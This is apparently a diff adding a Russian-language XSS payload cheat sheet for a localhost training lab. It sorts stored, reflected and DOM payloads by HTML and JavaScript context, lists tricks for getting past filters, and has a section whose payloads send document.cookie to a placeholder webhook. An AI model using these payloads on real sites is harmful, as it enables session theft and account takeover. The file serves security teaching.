@@ -1,0 +1,224 @@
+XSS Lab — справочник payload
+Только для учебной лаборатории на localhost. Не использовать на чужих сайтах.
+
+Формат: сначала тип XSS, потом контекст в HTML/JS, потом примеры.
+Подставляйте в поля форм, URL (?param=), hash (#key=) — как в задании.
+
+======================================================================
+ОБЩИЕ ПРИЁМЫ (все типы)
+======================================================================
+
+Проверка «есть ли XSS» (замените 1 на метку задания):
+
+  <script>alert(1)</script>
+  <img src=x onerror=alert(1)>
+  <svg/onload=alert(1)>
+
+Если <script> не срабатывает — часто контекст innerHTML или фильтр.
+Пробуйте: <img src=x onerror=alert(1)> или <svg onload=alert(1)>.
+
+Закрытие атрибута (value=, title=, href=):
+
+  "><img src=x onerror=alert(1)>
+  ' onclick=alert(1) x='
+
+Закрытие тега + новый элемент:
+
+  </textarea><img src=x onerror=alert(1)>
+  </b><img src=x onerror=alert(1)>
+
+======================================================================
+STORED XSS — payload сохраняется на сервере
+======================================================================
+
+Где искать: формы, комментарии, профиль, тикеты. Эффект видят все, кто
+откроет страницу (после F5 или при следующем визите).
+
+--- HTML-тело (lab1, lab2 message, practice визитка, доска) ---
+
+  <script>alert('stored')</script>
+  <img src=x onerror=alert('stored')>
+  <svg/onload=alert('stored')>
+  <b onclick=alert(1)>клик</b>
+
+--- Атрибут без кавычек / с кавычками (lab2 name, contacts title) ---
+
+  "><img src=x onerror=alert('stored-attr')>
+  ' onclick=alert(1) x='
+  " onmouseover=alert(1) x="
+
+--- Событие в атрибуте (practice «Команда», onmouseover) ---
+
+  ');alert(1);//
+  '-alert(1)-'
+
+  (зависит от обёртки: pulse('ВАШ_ВВОД') и т.п.)
+
+--- href / URL в stored-ссылке (practice «Без угловых скобок») ---
+
+  javascript:alert(1)
+  JaVaScRiPt:alert(1)
+
+--- JSON / script-контекст (practice «Тема оформления») ---
+
+  ";alert(1);//
+  '-alert(1)-'
+
+--- data-атрибут (practice «Профиль 2.0») ---
+
+  " data-x=""><img src=x onerror=alert(1)>
+
+Лаборатория:
+  /lab1          — текст комментария
+  /lab2          — поле «Имя» (не message)
+  /lab3          — ник + innerHTML в JS (stored + DOM)
+  /practice/1    — задания 1, 3, 6, 8
+
+======================================================================
+REFLECTED XSS — payload в URL, сервер отражает в ответе
+======================================================================
+
+Где искать: ?q=, ?tag=, ?link=, ?promo=, поиск. Эффект сразу при открытии
+URL; без параметра payload не виден.
+
+--- Отражение в HTML-тексте (/reflected/1?q=, practice tag) ---
+
+  /reflected/1?q=<img src=x onerror=alert('reflected')>
+  /reflected/1?q=<svg/onload=alert(1)>
+
+  URL-кодирование (если браузер режет символы):
+  %3Cimg%20src=x%20onerror=alert(1)%3E
+
+--- Отражение в атрибуте value (/reflected/2?name=) ---
+
+  " onmouseover=alert(1) x="
+  "><img src=x onerror=alert(1)>
+
+  Пример URL:
+  /reflected/2?name=" onmouseover=alert(1) x="
+
+--- Отражение в href (/practice/1/4?link=) ---
+
+  javascript:alert('reflected-href')
+  javascript:alert(document.domain)
+
+  Открыть ссылку на странице или перейти по URL с ?link=
+
+--- Отражение в value input (/practice/1/7?promo=) ---
+
+  "><img src=x onerror=alert(1)>
+  " onfocus=alert(1) autofocus="
+
+--- style= / частичное экранирование (practice 2) ---
+
+  ";alert(1);//
+  red";background:url(javascript:alert(1));"
+
+--- iframe src (/practice/2/10?page=) ---
+
+  javascript:alert(1)
+  data:text/html,<script>alert(1)</script>
+
+Лаборатория:
+  /reflected/1?q=
+  /reflected/2?name=
+  /practice/1/2?tag=
+  /practice/1/4?link=
+  /practice/1/7?promo=
+
+======================================================================
+DOM XSS — опасный код только в JavaScript браузера
+======================================================================
+
+Где искать: hash (#guest=), ?q= без отражения в HTML с сервера, innerHTML,
+document.write. View Source (Ctrl+U) может не показать payload — смотрите
+Elements и Console.
+
+--- innerHTML (dom/1, dom/2, practice hash) ---
+
+  <script>alert(1)</script>          ← обычно НЕ выполняется через innerHTML
+  <img src=x onerror=alert('dom')>   ← работает
+  <svg/onload=alert(1)>
+
+  /dom/1#guest=<img src=x onerror=alert(1)>
+  /dom/2?q=<img src=x onerror=alert(1)>
+
+--- document.write (practice 1, задание 9 «Статус заказа») ---
+
+  <img src=x onerror=alert('dom-write')>
+
+  /practice/1/9?code=<img src=x onerror=alert(1)>
+  (откройте ссылку «Заказ ORD-771» на странице)
+
+--- Hash-параметры (practice город, Base64) ---
+
+  /practice/1/5#city=<img src=x onerror=alert(1)>
+
+  Base64 в #b64= (practice 2):
+  Сначала закодируйте payload, например:
+  <img src=x onerror=alert(1)>
+  → подставьте в #b64=...
+
+--- Live preview без сервера (practice 1/10) ---
+
+  Ввод в textarea → innerHTML в превью:
+  <img src=x onerror=alert(1)>
+
+--- Обход фильтра alert (practice 2/4) ---
+
+  <img src=x onerror=confirm(1)>
+  <img src=x onerror=prompt(1)>
+  <img src=x onerror=eval('al'+'ert(1)')>
+
+Лаборатория:
+  /dom/1#guest=
+  /dom/2?q=
+  /lab3          — stored nick → innerHTML в таблице рейтинга
+
+======================================================================
+EXFILTRATION (Практика 3 — webhook)
+======================================================================
+
+Вместо alert — отправка cookie на webhook (URL с /practice/3):
+
+  <img src=x onerror="new Image().src='WEBHOOK_URL?c='+document.cookie">
+  <script>fetch('WEBHOOK_URL?c='+document.cookie)</script>
+
+  (script может быть отфильтрован — предпочтите img/onerror)
+
+Замените WEBHOOK_URL на адрес с страницы практики 3.
+
+======================================================================
+БЫСТРАЯ ТАБЛИЦА: ЧТО ПРОБОВАТЬ ПЕРВЫМ
+======================================================================
+
+| Контекст              | Первый payload                          |
+|-----------------------|-----------------------------------------|
+| HTML-тело             | <img src=x onerror=alert(1)>            |
+| Атрибут в кавычках    | "><img src=x onerror=alert(1)>          |
+| href ссылки           | javascript:alert(1)                     |
+| value input           | " onfocus=alert(1) autofocus="          |
+| innerHTML / DOM       | <img src=x onerror=alert(1)>            |
+| Фильтр <script>       | <svg/onload=alert(1)>                   |
+| Фильтр alert          | confirm(1) / eval('al'+'ert(1)')        |
+
+======================================================================
+ЛАБЫ НА ГЛАВНОЙ (localhost:3847)
+======================================================================
+
+STORED:
+  /lab1, /lab1/safe
+  /lab2, /lab2/safe
+  /lab3, /lab3/safe
+
+REFLECTED:
+  /reflected/1?q=
+  /reflected/2?name=
+
+DOM:
+  /dom/1#guest=
+  /dom/2?q=
+
+Safe-версии — для сравнения защиты (экранирование / CSP).
+
+Источник: XSS Lab (server.js, practice.js)
